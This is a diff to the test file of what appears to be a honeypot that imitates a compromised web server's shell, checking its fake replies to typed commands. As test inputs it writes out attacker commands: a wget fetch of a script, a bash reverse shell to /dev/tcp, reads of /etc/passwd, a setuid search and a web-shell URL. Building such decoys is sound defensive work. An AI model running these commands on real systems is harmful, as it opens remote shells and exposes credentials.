@@ -4,7 +4,7 @@
 import { test, mock } from "node:test";
 import assert from "node:assert/strict";
 import { DatabaseSync } from "node:sqlite";
-import { ANSWERS, SHELL_COMMANDS, SHELL_WAYS, run, shellAt, stateOf, typedIn } from "../src/command-line.js";
+import { ANSWERS, SHELL_COMMANDS, SHELL_WAYS, run, shellAt, shellDecoy, stateOf, typedIn } from "../src/command-line.js";
 import { withLabyrinth, forget } from "../src/index.js";
 import { MEMORY, noteWord, wordsOf } from "../src/memory.js";
 import { placeNumber } from "../src/planted.js";
@@ -306,9 +306,53 @@ test("typed commands do not use up the day's places for attacks", async () => {
   await type("wget http://192.0.2.7/a.sh");
   const rows = (await env.LABYRINTH_DB.prepare("SELECT kind, endless FROM requests ORDER BY id").all()).results.map((r) => r.endless).sort();
   assert.deepEqual(rows, [0, 1]);
+  await type("bash -i >& /dev/tcp/192.0.2.7/4444 0>&1");
+  assert.equal((await env.LABYRINTH_DB.prepare("SELECT count(*) AS n FROM requests WHERE endless = 0").all()).results[0].n, 2);
   for (let i = 0; i < MEMORY.words; i++) await noteWord(env, `junk${i}`, 1000 + i);
   await noteWord(env, "junk5", 2000);
   await noteWord(env, "lspci", 3000);
   const words = (await wordsOf(env, 1000)).map((w) => w.word);
   assert.ok(words.includes("lspci") && words.includes("junk5") && !words.includes("junk0") && words.length === MEMORY.words);
+});
+
+test("conditions, words in front of a command, and files named after it are heeded", async () => {
+  const { type } = firm();
+  const expected = [
+    ["[ 1 = 2 ] && id; [ -f /nope ] && id; [ $(id -u) -eq 0 ] && id; [ -x /usr/bin/python3 ] && id", ""], ["[ -f /etc/passwd ] && whoami; test -d /nope || whoami", "www-data\nwww-data\n"],
+    ["LANG=C id -u; (id -u; pwd); timeout 5 id -u; if [ -d /tmp ]; then id -u; fi", "33\n33\n/var/www/html\n33\n33\n"], ["command -v wget; type ls", "/usr/bin/wget\n/usr/bin/ls\n"],
+    ["head -c 4 /etc/passwd; tail -n +8 /etc/passwd | cut -d: -f1", "rooteve\n"], ["cut -d: -f1 /etc/passwd | head -1; sed -n 2p /etc/passwd | tr ':' ' ' | awk '{print $1}'; cat < /etc/hostname", "root\ndaemon\nfloor-old-1\n"],
+    ["ps aux | grep -v grep | awk '{if($3>30.0) print $2}' | xargs kill -9", ""], ["grep -E '^(root|ann):' /etc/passwd | cut -d: -f1; grep -c 'ann.*bash' /etc/passwd", "root\nann\n1\n"],
+    ["id ann; id #x", "uid=1000(ann) gid=1000(ann) groups=1000(ann),4(adm),27(sudo)\nuid=33(www-data) gid=33(www-data) groups=33(www-data)\n"], ["echo x > /tmp/t; /tmp/t; chmod +x /tmp/t; /tmp/t; ls -l /tmp/t | cut -d' ' -f1; find /tmp -name t -delete; ls /tmp/t", "sh: Permission denied\n-rwxr-xr-x\nls: No such file or directory\n"],
+    ["touch /var/tmp/a; touch /nope/a", "touch: No space left on device\ntouch: No such file or directory\n"],
+  ];
+  for (const [cmd, wanted] of expected) assert.equal(await out(type, cmd), wanted, cmd);
+  const setuid = await out(type, "find / -perm -4000 -type f | xargs ls -l");
+  assert.ok(setuid.split("\n").filter(Boolean).every((row) => row.startsWith("-rws")) && setuid.includes("chsh"));
+});
+
+test("whoever is signed in came before now, and the list of processes fits the web server's own", async () => {
+  mock.timers.setTime(Date.UTC(2026, 11, 29, 3, 5));
+  const { type, ask } = firm();
+  assert.match(await out(type, "who; last"), /2026-12-28 07:12[\s\S]* Mon Dec 28 07:12/);
+  const ps = await out(type, "ps aux");
+  assert.match(ps, /www-data +\d+ .* R +03:05 +0:00 ps aux\n$/);
+  const seen = [...(await ask("/server-status", { ip: "203.0.113.77" })).text.matchAll(/<td>(\d{4})<\/td>/g)].map((m) => m[1]);
+  assert.ok(seen.length > 5 && seen.every((pid) => new RegExp(` ${pid} `).test(ps)));
+});
+
+test("one request can only do so much, however it is written, and a broken row does no harm", () => {
+  const grid = Array(12).fill(Array(6).fill("rm").join("|")).join(";");
+  for (const cmd of [`sh -c '${grid}';`.repeat(9).slice(0, 999), "ls /*;".repeat(99), "du /|".repeat(99), "find / | xargs ls -la;".repeat(40)]) {
+    const s = stateOf(SEED, "firm.test", 2e9);
+    let loads = 0;
+    const { load } = s;
+    s.load = () => (loads++, load());
+    run(cmd, s);
+    assert.ok(loads < 25, cmd.slice(0, 20));
+  }
+  const url = new URL("https://old.firm.test/cmd.php?cmd=ls+-la+/tmp;stat+/tmp/e");
+  for (const at of [1e300, Infinity, -5, "x", null]) {
+    const visit = { now: 2e9, variant: 0, row: { at: 1.9e9, state: { n: 3, made: [["e", at, 0], ["f", 1.95e9, 2]] } }, over: false, closed: false };
+    assert.match(shellDecoy(url, visit, { secret: SEED, host: "firm.test", names: {}, planting: null }).body, /e\n/);
+  }
 });
